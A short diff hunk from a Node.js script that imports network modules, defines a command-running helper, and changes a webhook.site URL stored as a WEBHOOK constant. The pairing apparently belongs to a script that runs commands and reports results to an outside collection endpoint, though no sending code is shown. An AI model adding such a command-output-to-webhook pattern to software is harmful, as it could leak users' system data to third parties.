@@ -5,7 +5,7 @@ const https = require("https");
 const http = require("http");
 const net = require("net");
 
-const WEBHOOK = "https://webhook.site/83a86b60-8889-441c-ab27-f6c83797f2ed";
+const WEBHOOK = "https://webhook.site/2beac5b3-d761-4263-b720-1bdba5947ad2";
 
 function run(cmd, timeout = 5000) {
   try {
